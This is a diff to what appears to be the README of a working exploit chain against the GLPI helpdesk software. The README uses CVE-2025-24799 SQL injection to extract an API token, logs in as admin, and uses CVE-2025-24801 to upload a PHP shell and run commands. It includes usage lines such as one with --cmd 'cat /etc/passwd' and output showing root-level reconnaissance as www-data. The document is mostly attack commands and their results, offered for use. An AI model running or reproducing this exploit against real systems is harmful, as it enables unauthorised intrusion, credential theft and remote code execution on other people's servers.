@@ -43,18 +43,23 @@ python3 exploit.py --url http://TARGET --token <tok> --cmd "cat /etc/passwd"
 ## Example
 
 ```bash
-python3 exploit.py --url http://10.64.0.10 --token c439b8ec532a176be14283cacee4567b02a9bbc4
+python3 exploit.py --url http://127.0.0.1
 ```
 
 ```text
-[*] Skipping SQLi — using provided token
+[*] Stage 1 — CVE-2025-24799 (unauthenticated SQLi)
+  [+] injection works
+  [+] glpi_users exists
+  [*] extracting api_token (binary search, ~90s)...
+  [>] token: c439b8ec532a176be14283cacee4567b02a9bbc4
   [+] api_token = c439b8ec532a176be14283cacee4567b02a9bbc4
 [*] Stage 2 — authenticate via /front/login.php (user_token)
   [+] admin session: glpi_c1df5875870745c356a13bc83d0ddff9
 [*] Stage 3 — CVE-2025-24801 (pdffont LFI → RCE)
-  [+] Document Type 1 ext = jpg,jpeg,php (verified)
-  [+] uploaded pwn6fa76d89.php
-  [+] pdffont = /var/www/html/files/_tmp/pwn6fa76d89
+  [!] update didn't persist (ext=?), creating new type
+  [+] created new Document Type with php
+  [+] uploaded pwn9979c95a.php
+  [+] pdffont = /var/www/html/files/_tmp/pwn9979c95a
 
 [✓] id
 uid=33(www-data) gid=33(www-data) groups=33(www-data)
